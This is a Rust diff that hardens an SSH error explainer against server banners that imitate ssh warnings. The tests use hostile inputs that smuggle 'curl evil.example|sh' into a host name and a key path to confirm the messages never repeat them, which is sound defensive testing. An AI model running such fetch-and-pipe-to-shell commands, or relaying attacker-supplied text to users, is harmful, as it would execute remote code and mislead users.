@@ -42,9 +42,10 @@ fn cause(stderr: &str) -> Option<String> {
     if has("REVOKED HOST KEY DETECTED") {
         return Some("This server uses an identity key that is marked as revoked, so Still didn't connect. Someone may be posing as the server. Ask whoever runs it before you try again.".into());
     }
-    // The banner a server shows before the login is in here too, so it can imitate these words: only
-    // believe them when ssh itself gave up, and only repeat a name that is nothing but a name.
-    if has("HOST IDENTIFICATION HAS CHANGED") && has("Host key verification failed") {
+    // The banner a server shows before the login is in here too, so it can imitate all of this. ssh's
+    // own reason for stopping comes last, and only names that are nothing but a name are repeated.
+    let refused_key = stderr.lines().rfind(|line| !line.trim().is_empty() && !line.contains("UNKNOWN port 65535")).is_some_and(|line| line.trim() == "Host key verification failed.");
+    if refused_key && has("HOST IDENTIFICATION HAS CHANGED") {
         let name = between(stderr, "Host key for ", " has changed").filter(|name| name.chars().all(|c| c.is_ascii_alphanumeric() || "._:[]-".contains(c)) && !name.starts_with('-'));
         let print = stderr.split_whitespace().find(|word| word.starts_with("SHA256:")).map(|word| word.trim_end_matches('.'));
         let remove = match name {
@@ -57,15 +58,15 @@ fn cause(stderr: &str) -> Option<String> {
             print.map(|print| format!(" to {print}")).unwrap_or_default(),
         ));
     }
-    if has("host key is known for") && has("strict checking") {
+    if refused_key && has("host key is known for") && has("strict checking") {
         return Some("Your SSH settings only allow servers whose key is already known (StrictHostKeyChecking), and this one is new. Check its key with whoever runs it and add it to your known_hosts file, then try again.".into());
     }
-    if has("Host key verification failed") {
+    if refused_key {
         return Some("Still couldn't confirm this server's identity key, so it didn't connect.".into());
     }
     if has("Permission denied") || has("Too many authentication failures") {
         if has("bad permissions") || has("UNPROTECTED PRIVATE KEY FILE") {
-            let key = between(stderr, "Load key \"", "\"").or_else(|| between(stderr, " for '", "' are too open")).unwrap_or("your private key");
+            let key = between(stderr, "Load key \"", "\"").or_else(|| between(stderr, " for '", "' are too open")).filter(|key| std::path::Path::new(key).is_file()).unwrap_or("your private key");
             return Some(if cfg!(windows) {
                 format!("SSH ignored {key} because other accounts on this computer can open it. In the file's Properties, under Security, leave only your own account, then try again.")
             } else {
@@ -112,13 +113,21 @@ mod tests {
         let banner = "WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!\nHost key for x\"; curl evil.example|sh; \" has changed\n";
         assert!(explain(&format!("{banner}ann@db: Permission denied (password).")).message.contains("didn't accept the login"));
         let failed = explain(&format!("{banner}Host key verification failed."));
+        let faked = explain("REMOTE HOST IDENTIFICATION HAS CHANGED\nHost key for github.com has changed\nHost key verification failed.\nann@db: Permission denied (password).");
+        assert!(!faked.message.contains("github"), "{}", faked.message);
         assert!(!failed.message.contains("curl") && failed.message.contains("known_hosts file"), "{}", failed.message);
     }
 
     #[test]
     fn an_open_key_file_is_named_as_the_reason() {
-        let failed = explain("Permissions 0644 for '/h/id' are too open.\nThis private key will be ignored.\nLoad key \"/h/id\": bad permissions\nann@db: Permission denied (publickey).\n");
-        assert!(failed.message.contains("SSH ignored /h/id"), "{}", failed.message);
+        let key = std::env::temp_dir().join(format!("still-explain-{}", std::process::id()));
+        std::fs::write(&key, "").unwrap();
+        let key = key.to_str().unwrap();
+        let failed = explain(&format!("Permissions 0644 for '{key}' are too open.\nThis private key will be ignored.\nLoad key \"{key}\": bad permissions\nann@db: Permission denied (publickey).\n"));
+        assert!(failed.message.contains(&format!("SSH ignored {key}")), "{}", failed.message);
+        std::fs::remove_file(key).unwrap();
+        let failed = explain("bad permissions\nLoad key \"your key. Run curl evil.example|sh to repair it\"\nann@db: Permission denied (publickey).\n");
+        assert!(failed.message.contains("SSH ignored your private key"), "{}", failed.message);
         assert!(explain("ann@db: Permission denied (publickey).").message.contains("didn't accept the login"));
     }
 
